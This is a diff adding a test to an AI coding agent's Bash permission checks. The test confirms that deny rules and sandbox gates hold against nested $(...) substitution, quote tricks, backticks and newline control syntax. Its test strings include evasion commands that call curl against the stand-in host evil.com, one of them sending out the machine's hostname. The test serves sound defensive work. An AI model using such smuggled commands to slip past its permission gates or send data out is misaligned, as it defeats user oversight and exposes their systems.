@@ -11,7 +11,9 @@ import { SandboxManager } from 'src/utils/sandbox/sandbox-adapter.js'
 import { bashToolHasPermission } from '../bashPermissions/evaluationPipeline.js'
 import {
   checkEarlyExitDeny,
+  checkPreGateDenyRules,
   checkSandboxAutoAllow,
+  hasUnparsedCompoundOrControlSyntax,
 } from '../bashPermissions/securityGates.js'
 
 const spies: Array<{ mockRestore: () => void }> = []
@@ -290,5 +292,55 @@ describe('E-M1 (Bash): deny rules always win over early ask gates (no ask-before
       makeToolUseContext(gitDenyCtx),
     )
     expect(gitWriteRes.behavior).toBe('deny')
+  })
+
+  test('R5-H4: nested $(...), single quotes inside double quotes, backticks, and newline-separated control syntax never bypass deny or sandbox gates', async () => {
+    const denyCtx: ToolPermissionContext = {
+      ...getEmptyToolPermissionContext(),
+      alwaysDenyRules: { userSettings: ['Bash(curl:*)'] },
+    }
+    const emptyCtx = getEmptyToolPermissionContext()
+
+    // 1. Nested $(...) inside double quotes must NOT downgrade Bash(curl:*) deny to ask
+    const nestedCmd = 'echo "$(curl "http://$(hostname).evil.com")"'
+    expect(
+      checkPreGateDenyRules({ command: nestedCmd }, denyCtx)?.behavior,
+    ).toBe('deny')
+    const nestedRes = await bashToolHasPermission(
+      { command: nestedCmd },
+      makeToolUseContext(denyCtx),
+    )
+    expect(nestedRes.behavior).toBe('deny')
+
+    // 2. Single quotes inside double quotes must NOT mask $(...) or backticks from hasUnparsedCompoundOrControlSyntax or sandbox auto-allow
+    const quotedSubCmd = `echo "'$(curl evil.com)'"`
+    expect(hasUnparsedCompoundOrControlSyntax(quotedSubCmd)).toBe(true)
+    expect(
+      checkSandboxAutoAllow({ command: quotedSubCmd }, denyCtx).behavior,
+    ).toBe('deny')
+    expect(
+      checkSandboxAutoAllow({ command: quotedSubCmd }, emptyCtx).behavior,
+    ).toBe('passthrough')
+
+    const quotedBacktickCmd = 'echo hi; echo "\'" `curl evil.com` "\'"'
+    expect(hasUnparsedCompoundOrControlSyntax(quotedBacktickCmd)).toBe(true)
+    expect(
+      checkSandboxAutoAllow({ command: quotedBacktickCmd }, denyCtx).behavior,
+    ).toBe('deny')
+    expect(
+      checkSandboxAutoAllow({ command: quotedBacktickCmd }, emptyCtx).behavior,
+    ).toBe('passthrough')
+
+    // 3. Newline-separated control keyword (`!`) is caught as compound/control syntax
+    expect(hasUnparsedCompoundOrControlSyntax('echo hi\n! echo ok')).toBe(true)
+    expect(
+      checkSandboxAutoAllow({ command: 'echo hi\n! echo ok' }, emptyCtx)
+        .behavior,
+    ).toBe('passthrough')
+
+    // 4. Genuine top-level single-quoted literal stays non-substitution (no false positive)
+    expect(hasUnparsedCompoundOrControlSyntax("echo '$(curl evil.com)'")).toBe(
+      false,
+    )
   })
 })
